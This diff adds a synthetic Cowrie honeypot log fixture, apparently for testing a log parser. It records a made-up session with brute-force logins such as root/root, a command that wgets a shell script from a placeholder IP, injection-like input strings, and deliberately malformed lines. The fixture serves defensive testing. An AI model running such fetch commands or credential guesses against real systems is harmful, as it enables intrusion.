@@ -1,0 +1,12 @@
+{"eventid":"cowrie.session.connect","session":"aaaa1111","src_ip":"203.0.113.7","timestamp":"2026-01-10T09:00:00.000000Z","note":"SYNTHETIC"}
+{"eventid":"cowrie.login.failed","session":"aaaa1111","src_ip":"203.0.113.7","username":"root","password":"root","timestamp":"2026-01-10T09:00:01.000000Z"}
+{"eventid":"cowrie.login.failed","session":"aaaa1111","src_ip":"203.0.113.7","username":"jane.doe","password":"fixture-pass","timestamp":"2026-01-10T09:00:02.000000Z"}
+{"eventid":"cowrie.login.success","session":"aaaa1111","src_ip":"203.0.113.7","username":"admin","password":"fixture-pass","timestamp":"2026-01-10T09:00:03.000000Z"}
+{"eventid":"cowrie.command.input","session":"aaaa1111","input":"wget http://198.51.100.23/a.sh; curl https://www.example.com/b","timestamp":"2026-01-10T09:00:04.000000Z"}
+{"eventid":"cowrie.command.input","session":"aaaa1111","input":"ping 2001:db8::1 `<img src=x>` [click](http://example.org)","timestamp":"2026-01-10T09:00:05.000000Z"}
+{"eventid":"cowrie.session.file_download.failed","session":"aaaa1111","url":"http://198.51.100.23/a.sh","timestamp":"2026-01-10T09:00:06.000000Z"}
+{"eventid":"cowrie.session.file_download","session":"aaaa1111","url":"ftp://files.example.net/c.bin","shasum":"0000000000000000000000000000000000000000000000000000000000000000","timestamp":"2026-01-10T09:00:07.000000Z"}
+{"eventid":"cowrie.session.closed","session":"aaaa1111","src_ip":"203.0.113.7","timestamp":"2026-01-10T09:00:08.000000Z"}
+this line is deliberately broken
+{"session":"bbbb2222","message":"deliberately has no eventid"}
+{"eventid":"cowrie.session.connect","session":"bbbb2222","src_ip":"2001:db8::99","timestamp":"2026-01-10T09:05:00.000000Z"}
